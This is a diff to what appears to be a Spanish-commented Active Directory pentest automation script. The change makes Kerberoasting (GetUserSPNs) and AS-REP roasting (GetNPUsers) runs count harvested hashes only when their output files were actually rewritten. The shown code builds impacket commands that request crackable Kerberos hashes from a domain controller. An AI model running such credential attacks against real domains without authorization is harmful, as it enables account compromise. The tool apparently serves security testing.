@@ -16330,6 +16330,17 @@ def _count_roast(out):
     return len(re.findall(r"\$krb5(?:asrep|tgs)\$", out or ""))
 
 
+def _file_sig(path):
+    """(mtime_ns, tamaño) de `path`, o None si no existe. Para saber si un comando REESCRIBIÓ su
+    fichero de salida: un kerb.txt/asrep.txt de una ejecución anterior (o de otra credencial) no
+    debe contarse como resultado de la actual."""
+    try:
+        st = os.stat(path)
+        return (st.st_mtime_ns, st.st_size)
+    except OSError:
+        return None
+
+
 def _count_roast_file(path):
     """Como _count_roast, pero leyendo el FICHERO de '-outputfile' en vez de stdout — GetUserSPNs/
     GetNPUsers (impacket 0.13.1, GetUserSPNs.py: 'if fd is None: print(entry) else:
@@ -18034,13 +18045,14 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                   + (["-k", "-dc-host", dc_host] if (use_krb and dc_host) else (["-k"] if use_krb else [])))
         k_ident = f"{domain}/{u}:{'' if is_hash else (secret or '')}"
         _k_cmd = [getuserspns, k_ident] + k_auth + ["-request", "-dc-ip", ip, "-outputfile", kerb_outfile]
+        _k_pre = _file_sig(kerb_outfile)     # un kerb.txt previo sin reescribir NO es de esta ejecución
         rc, out = _run_capture_retry(_k_cmd, timeout=90, quiet=True)
-        n = _count_roast_file(kerb_outfile)
+        n = _count_roast_file(kerb_outfile) if _file_sig(kerb_outfile) != _k_pre else 0
         # Reloj desviado (KRB_AP_ERR_SKEW): se re-sincroniza con el helper de siempre y se repite UNA
         # vez (igual que certipy/_kerberos_fallback); con --resume/--no-footprint nadie lo había hecho.
         if n == 0 and _KRB_SKEW_RE.search(out or "") and _try_clock_sync(res, ip):
             rc, out = _run_capture_retry(_k_cmd, timeout=90, quiet=True)
-            n = _count_roast_file(kerb_outfile)
+            n = _count_roast_file(kerb_outfile) if _file_sig(kerb_outfile) != _k_pre else 0
         if not _getuserspns_have:
             res["missing"].append(f"{getuserspns} (impacket-scripts / pip install impacket)")
         # rc=None = timeout con salida PARCIAL (sobre el túnel): _count_roast subcuenta y se
@@ -18091,11 +18103,12 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                   + (["-k", "-dc-host", dc_host] if (use_krb and dc_host) else (["-k"] if use_krb else [])))
         g_ident = f"{domain}/{u}:{'' if is_hash else (secret or '')}"
         _g_cmd = [getnpusers, g_ident] + g_auth + ["-request", "-dc-ip", ip, "-outputfile", asrep_outfile]
+        _g_pre = _file_sig(asrep_outfile)
         rc, out = _run_capture_retry(_g_cmd, timeout=90, quiet=True)
-        n = _count_roast_file(asrep_outfile)
+        n = _count_roast_file(asrep_outfile) if _file_sig(asrep_outfile) != _g_pre else 0
         if n == 0 and _KRB_SKEW_RE.search(out or "") and _try_clock_sync(res, ip):
             rc, out = _run_capture_retry(_g_cmd, timeout=90, quiet=True)
-            n = _count_roast_file(asrep_outfile)
+            n = _count_roast_file(asrep_outfile) if _file_sig(asrep_outfile) != _g_pre else 0
         if not _getnpusers_have:
             res["missing"].append(f"{getnpusers} (impacket-scripts / pip install impacket)")
         _gpart = " (POSIBLEMENTE INCOMPLETO — GetNPUsers superó el timeout de 90s; relánzalo a mano)" if (rc is None and _getnpusers_have) else ""
